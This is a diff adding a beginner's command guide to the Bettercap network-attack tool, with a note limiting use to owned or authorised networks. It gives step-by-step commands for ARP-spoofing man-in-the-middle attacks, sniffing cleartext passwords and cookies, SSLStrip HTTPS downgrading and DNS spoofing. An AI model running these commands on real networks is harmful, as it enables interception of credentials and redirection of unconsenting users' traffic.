@@ -1,0 +1,60 @@
+Bettercap Beginner's Guide
+
+Note: Only test Bettercap on networks and devices you own or have explicit permission to test.
+
+1. Starting Bettercap & Basic Navigation
+
+ip a - Find your network interface name (e.g., eth0 or wlan0).
+sudo bettercap -iface wlan0 - Start Bettercap on your chosen network card.
+help - List all available modules.
+help [module_name] - Show commands and options for a specific module (e.g., help net.sniff).
+active - Show which modules are currently running in the background.
+clear - Clear the terminal screen.
+quit - Stop modules and exit Bettercap.
+
+2. Network Discovery (Reconnaissance)
+
+Before running any test, scan the local network to find the router and active devices.
+
+net.probe on - Scan the network (using ARP/ICMP/UDP) to discover active IP addresses.
+net.show - Display a table of discovered devices (IP address, MAC address, vendor, name).
+ticker on - Automatically refresh the display every few seconds to see live changes.
+
+3. Man-in-the-Middle (MiTM) via ARP Spoofing
+
+This positions your computer between the target device and the router so traffic flows through you.
+
+set arp.spoof.targets 192.168.1.15 - Set the target IP (use commas for multiple; leave empty for the whole network).
+set arp.spoof.fullduplex true - Intercept traffic in both directions (target -> router and router -> target).
+arp.spoof on - Start the ARP spoofing attack.
+
+4. Traffic Sniffing & Analysis
+
+Once traffic passes through your machine, you can monitor or capture it.
+
+net.sniff on - Start capturing packets and display unencrypted passwords, cookies, and URLs (HTTP, FTP, SMTP).
+set net.sniff.local true - Include traffic from your own computer in the capture.
+set net.sniff.output capture.pcap - Save captured packets to a file for later analysis in Wireshark.
+
+Handling HTTPS (SSLStrip / HSTS Bypass):
+Modern sites use HTTPS encryption. You can try downgrading connections to plain HTTP using the proxy:
+
+set http.proxy.sslstrip true - Attempt to downgrade HTTPS links to HTTP.
+http.proxy on - Start the HTTP proxy.
+
+5. DNS Spoofing (Traffic Redirection)
+
+Redirect a target from a real website to a custom IP address (such as your own local web server).
+
+set dns.spoof.domains example.com, testsite.local - Choose which domains to redirect.
+set dns.spoof.address 192.168.1.10 - Set the IP address where the target will be sent.
+dns.spoof on - Activate DNS redirection.
+
+6. Clean Shutdown
+
+Always turn off active modules cleanly so the target device keeps its internet connection.
+
+dns.spoof off
+net.sniff off
+arp.spoof off
+quit
